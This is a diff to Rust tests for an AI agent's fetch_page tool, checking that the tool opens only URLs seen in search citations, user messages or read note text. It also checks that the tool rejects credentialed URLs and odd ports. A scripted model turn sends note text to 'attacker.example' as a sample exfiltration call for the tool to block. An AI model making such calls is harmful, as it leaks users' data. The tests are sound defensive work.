@@ -80,12 +80,12 @@ const LOCAL: &str = "127.0.0.1 is a private or local address";
 /// whose `cost` includes the search. The shape follows OpenRouter's documented
 /// annotation and usage schemas; it is not a capture of the live API.
 fn searched_turn() -> Script {
-    let text = "Found [it](http://127.0.0.1:9/from-search) and http://127.0.0.1:9/only-in-text.";
+    let text = "Found [it](http://127.0.0.1/from-search) and http://127.0.0.1/only-in-text.";
     let citation = json!({"annotations": [{"type": "url_citation", "url_citation": {
-        "url": "http://127.0.0.1:9/from-search#top", "title": "Found",
+        "url": "http://127.0.0.1/from-search#top", "title": "Found",
         "content": "an Exa highlight", "start_index": 6, "end_index": 43}}]});
     let call = json!({"tool_calls": [{"index": 0, "id": "c1", "type": "function",
-        "function": {"name": "fetch_page", "arguments": r#"{"url":"http://127.0.0.1:9/from-search"}"#}}]});
+        "function": {"name": "fetch_page", "arguments": r#"{"url":"http://127.0.0.1/from-search"}"#}}]});
     let usage = sse(&json!({
         "id": "gen-1",
         "model": "test/model",
@@ -144,7 +144,7 @@ async fn fetch_page_opens_only_urls_the_web_search_cited() {
         let model = stand(vec![
             searched_turn(),
             fetch_call("c2", "https://attacker.example/?notes=Hello%20hi%20there"),
-            fetch_call("c3", "http://127.0.0.1:9/only-in-text"),
+            fetch_call("c3", "http://127.0.0.1/only-in-text"),
             text_reply(&["done"]),
         ])
         .await;
@@ -185,7 +185,7 @@ async fn fetch_page_opens_only_urls_the_web_search_cited() {
 
         // The citation is kept with the conversation.
         let stand2 = stand(vec![
-            fetch_call("c4", "http://127.0.0.1:9/from-search"),
+            fetch_call("c4", "http://127.0.0.1/from-search"),
             text_reply(&["done"]),
         ])
         .await;
@@ -207,14 +207,14 @@ async fn urls_from_user_messages_stay_allowed_after_reopening() {
         let recorder = Arc::new(Recorder::default());
         let (_dir, session) = web_session(Conversation::new(1), &stand1, recorder.clone());
         session
-            .send("Summarise http://127.0.0.1:9/mine, please.".into())
+            .send("Summarise http://127.0.0.1/mine, please.".into())
             .unwrap();
         recorder.wait_for(is_finished).await;
         let saved = session.export();
 
         let stand2 = stand(vec![
-            fetch_call("c1", "http://127.0.0.1:9/mine"),
-            fetch_call("c2", "http://127.0.0.1:9/other"),
+            fetch_call("c1", "http://127.0.0.1/mine"),
+            fetch_call("c2", "http://127.0.0.1/other"),
             text_reply(&["done"]),
         ])
         .await;
@@ -238,15 +238,15 @@ async fn fetch_page_opens_urls_only_from_the_part_of_a_note_it_read() {
     within_20s(async {
         // The first part of a long note is 12,000 characters; the second URL is past it.
         let long = format!(
-            "See http://127.0.0.1:9/read-part for more. {}and http://127.0.0.1:9/unread-part",
+            "See http://127.0.0.1/read-part for more. {}and http://127.0.0.1/unread-part",
             "word ".repeat(3_000)
         );
         let model = stand(vec![
             tool_call("c1", "read_note", &[r#"{"id":"Links"}"#]),
-            fetch_call("c2", "http://127.0.0.1:9/read-part"),
-            fetch_call("c3", "http://127.0.0.1:9/unread-part"),
-            fetch_call("c4", "http://127.0.0.1:9/read-part?notes=hi%20there"),
-            fetch_call("c5", "http://127.0.0.1:9/read-partfor"),
+            fetch_call("c2", "http://127.0.0.1/read-part"),
+            fetch_call("c3", "http://127.0.0.1/unread-part"),
+            fetch_call("c4", "http://127.0.0.1/read-part?notes=hi%20there"),
+            fetch_call("c5", "http://127.0.0.1/read-partfor"),
             text_reply(&["done"]),
         ])
         .await;
@@ -278,7 +278,7 @@ async fn fetch_page_opens_urls_only_from_the_part_of_a_note_it_read() {
 #[tokio::test(flavor = "multi_thread", worker_threads = 2)]
 async fn a_file_without_the_url_list_rebuilds_it_on_reopening() {
     within_20s(async {
-        let notes = [("Links", "See http://127.0.0.1:9/in-note.")];
+        let notes = [("Links", "See http://127.0.0.1/in-note.")];
         let stand1 = stand(vec![
             tool_call("c1", "read_note", &[r#"{"id":"Links"}"#]),
             text_reply(&["noted"]),
@@ -288,19 +288,19 @@ async fn a_file_without_the_url_list_rebuilds_it_on_reopening() {
         let (_dir, session) =
             web_session_with(&notes, Conversation::new(1), &stand1, recorder.clone());
         session
-            .send("Read Links and http://127.0.0.1:9/mine".into())
+            .send("Read Links and http://127.0.0.1/mine".into())
             .unwrap();
         recorder.wait_for(is_finished).await;
         let mut saved: Value = serde_json::from_str(&session.export()).unwrap();
-        for url in ["http://127.0.0.1:9/mine", "http://127.0.0.1:9/in-note"] {
+        for url in ["http://127.0.0.1/mine", "http://127.0.0.1/in-note"] {
             assert!(saved["seen_urls"].as_array().unwrap().contains(&json!(url)));
         }
         saved.as_object_mut().unwrap().remove("seen_urls");
 
         let stand2 = stand(vec![
-            fetch_call("c2", "http://127.0.0.1:9/mine"),
-            fetch_call("c3", "http://127.0.0.1:9/in-note"),
-            fetch_call("c4", "http://127.0.0.1:9/other"),
+            fetch_call("c2", "http://127.0.0.1/mine"),
+            fetch_call("c3", "http://127.0.0.1/in-note"),
+            fetch_call("c4", "http://127.0.0.1/other"),
             text_reply(&["done"]),
         ])
         .await;
@@ -317,6 +317,39 @@ async fn a_file_without_the_url_list_rebuilds_it_on_reopening() {
         }
         let other = tool_error(&events, "c4");
         assert!(other.contains(UNSEEN), "{other}");
+    })
+    .await;
+}
+
+/// A URL with a user name or password, or on a port other than 80, 443 and 8080, never
+/// joins the list even from a user message, and fetch_page says why it refuses it.
+#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+async fn credentials_and_odd_ports_never_join_the_list() {
+    within_20s(async {
+        let stand = stand(vec![
+            fetch_call("c1", "http://user:hunter2@127.0.0.1/a"),
+            fetch_call("c2", "http://127.0.0.1:22/b"),
+            text_reply(&["done"]),
+        ])
+        .await;
+        let recorder = Arc::new(Recorder::default());
+        let (_dir, session) = web_session(Conversation::new(1), &stand, recorder.clone());
+        session
+            .send("Read http://user:hunter2@127.0.0.1/a and http://127.0.0.1:22/b".into())
+            .unwrap();
+        recorder.wait_for(is_finished).await;
+
+        let events = recorder.all();
+        let credentials = tool_error(&events, "c1");
+        assert!(
+            credentials.contains("user name or password"),
+            "{credentials}"
+        );
+        assert!(!credentials.contains("hunter2"), "{credentials}");
+        let port = tool_error(&events, "c2");
+        assert!(port.contains("port 22"), "{port}");
+        let saved: Value = serde_json::from_str(&session.export()).unwrap();
+        assert_eq!(saved["seen_urls"], json!([]), "{}", saved["seen_urls"]);
     })
     .await;
 }
